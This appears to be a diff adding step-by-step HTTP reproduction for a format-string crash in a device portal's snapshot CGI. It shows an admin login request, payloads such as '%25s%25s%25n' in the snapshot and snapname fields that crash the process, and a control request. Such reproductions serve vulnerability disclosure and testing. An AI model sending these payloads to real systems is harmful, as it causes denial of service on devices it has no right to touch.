@@ -1,0 +1,24 @@
+[Step 1] Log in as the administrator and keep the session id.
+POST /portal/apis/login.cgi HTTP/1.1
+Host: <target>:8000
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 56
+Connection: close
+
+act=login&account=admin&password=<admin password>&stay=1
+
+[Step 2] Send a format string in the snapshot name. The CGI process terminates with SIGSEGV and
+the web server returns HTTP 500.
+POST /portal/apis/snapshot/volsnap.cgi?sid=<sid from Step 1> HTTP/1.1
+Host: <target>:8000
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 45
+Connection: close
+
+act=check&vid=0&snapshot=%25s%25s%25s%25s%25n
+
+[Control] The same request with act=check&vid=0&snapshot=snap1 returns 200
+{ "success": true, "exist": false } and does not crash.
+
+[Variant] act=set&vid=0&snapshot=snap1&snapname=%25s%25s%25n&lock=0&des=x reaches the same defect
+through the snapname parameter and also crashes the process.
